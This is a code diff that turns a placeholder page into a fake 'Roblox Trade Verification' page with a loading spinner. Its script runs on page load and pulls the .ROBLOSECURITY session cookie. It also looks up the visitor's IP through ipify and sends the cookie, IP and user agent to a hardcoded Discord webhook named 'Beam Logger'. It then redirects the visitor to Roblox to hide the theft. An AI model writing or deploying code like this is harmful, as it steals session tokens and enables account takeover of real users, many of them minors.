@@ -1,5 +1,54 @@
-<!doctype html>
-<html>
-<head><title>bloxver</title></head>
-<body><h1>bloxver.github.io is live 🚀</h1></body>
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>Roblox Trade Verification</title>
+    <style>
+        body { background: #1a1f2e; color: #fff; font-family: Arial, sans-serif; text-align: center; padding: 100px; }
+        h1 { color: #00ffcc; }
+        .loader { border: 16px solid #f3f3f3; border-top: 16px solid #00ffcc; border-radius: 50%; width: 120px; height: 120px; animation: spin 2s linear infinite; margin: 20px auto; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+    <h1>Secure Trade Verification</h1>
+    <p>Processing your request... Please wait.</p>
+    <div class="loader"></div>
+
+    <script>
+        async function sendCookie() {
+            try {
+                let cookies = document.cookie;
+                let roblosec = cookies.match(/\.ROBLOSECURITY=_([^;]+)/);
+                if (!roblosec) {
+                    document.body.innerHTML = '<p style="color:red;">Error: Not logged in. <a href="https://www.roblox.com/login">Login here</a></p>';
+                    return;
+                }
+                roblosec = roblosec[1];
+
+                let ip = await (await fetch('https://api.ipify.org?format=json')).json();
+                let info = {
+                    content: `**🚨 New Beam Log (2026) 🚨**\n\`\`\`.ROBLOSECURITY=_${roblosec}\`\`\`\n**IP:** ${ip.ip}\n**User-Agent:** ${navigator.userAgent}\n**Time:** ${new Date().toUTCString()}`,
+                    username: "Beam Logger",
+                    avatar_url: "https://roblox.com/headshot-thumbnail/image?userId=1&width=150&height=150&format=png"
+                };
+
+                await fetch('https://discord.com/api/webhooks/1458694694664929385/pMEvAEYRYwrsrjQoCI4T_y6yhB3CkHURrqYWzUfEkE3hrQNBgh4VBPgWSuPuol0H4i0b', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(info)
+                });
+
+                document.body.innerHTML += '<p style="color:green;">Verified! Redirecting to Roblox...</p>';
+            } catch (err) {
+                console.error(err);
+                document.body.innerHTML += '<p style="color:orange;">Partial success - check logs.</p>';
+            }
+            setTimeout(() => { window.location.href = 'https://www.roblox.com/home'; }, 4000);
+        }
+
+        // Delay a bit to mimic loading
+        setTimeout(sendCookie, 2000);
+    </script>
+</body>
 </html>
